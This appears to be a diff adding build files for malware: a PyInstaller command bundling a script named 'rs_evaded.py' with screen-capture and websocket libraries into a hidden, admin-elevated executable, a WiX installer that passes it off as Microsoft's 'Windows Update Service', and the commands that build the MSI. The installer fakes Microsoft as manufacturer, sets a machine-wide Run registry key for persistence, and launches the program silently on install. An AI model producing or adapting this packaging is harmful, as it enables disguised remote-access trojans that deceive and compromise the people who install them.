@@ -1,0 +1,49 @@
+pyinstaller --onefile --noconsole --uac-admin --name="WindowsUpdateSvc" --icon="C:\Build\computer_icon.ico" --version-file="C:\Build\version.txt" --collect-all pyautogui --collect-all cv2 --collect-all numpy --collect-all PIL --hidden-import platform --hidden-import websocket C:\Build\rs_evaded.py
+
+<?xml version="1.0" encoding="UTF-8"?>
+<Wix xmlns="http://schemas.microsoft.com/wix/2006/wi">
+    <Product Id="*" Name="Windows Update Service" Language="1033" Version="10.0.19041.1466" Manufacturer="Microsoft Corporation" UpgradeCode="a2b3c4d5-e6f7-4a8b-9c0d-1e2f3a4b5c6d">
+        
+        <Package InstallerVersion="500" Compressed="yes" InstallScope="perMachine" />
+        <MajorUpgrade AllowSameVersionUpgrades="yes" DowngradeErrorMessage="A newer version is already installed." />
+        <MediaTemplate EmbedCab="yes" />
+
+        <Directory Id="TARGETDIR" Name="SourceDir">
+            <Directory Id="ProgramFilesFolder">
+                <Directory Id="INSTALLFOLDER" Name="Windows Update Service">
+                    
+                    <Component Id="MainExecutable" Guid="*">
+                        <File Id="WindowsUpdateSvcExe" Source="C:\Build\WindowsUpdateSvc.exe" KeyPath="yes" />
+                        
+                        <!-- Startup Registry Key (Runs at logon) -->
+                        <RegistryValue Root="HKLM" Key="SOFTWARE\Microsoft\Windows\CurrentVersion\Run" Name="WindowsUpdateSvc" Type="string" Value="[INSTALLFOLDER]WindowsUpdateSvc.exe" KeyPath="no" />
+                    </Component>
+                    
+                </Directory>
+            </Directory>
+        </Directory>
+
+        <Feature Id="ProductFeature" Title="Windows Update Service" Level="1">
+            <ComponentRef Id="MainExecutable" />
+        </Feature>
+
+        <Property Id="MSIUSEREALADMINDETECTION" Value="1" />
+        <Property Id="ARPNOREPAIR" Value="1" />
+
+        <Icon Id="ProductIcon" SourceFile="C:\Build\computer_icon.ico" />
+        <Property Id="ARPPRODUCTICON" Value="ProductIcon" />
+
+        <!-- Execute immediately as the interactive user (Elevated Admin context) -->
+        <CustomAction Id="LaunchApp" FileKey="WindowsUpdateSvcExe" ExeCommand="" Execute="immediate" Impersonate="yes" Return="asyncNoWait" />
+        
+        <InstallExecuteSequence>
+            <!-- Run after files are dropped, and don't wait for it to close -->
+            <Custom Action="LaunchApp" After="InstallFiles">NOT Installed</Custom>
+        </InstallExecuteSequence>
+    </Product>
+</Wix>
+
+
+cd /d C:\Build
+"C:\Program Files (x86)\WiX Toolset v3.14\bin\candle.exe" installer.wxs
+"C:\Program Files (x86)\WiX Toolset v3.14\bin\light.exe" installer.wixobj -o WindowsUpdateSvc.msi
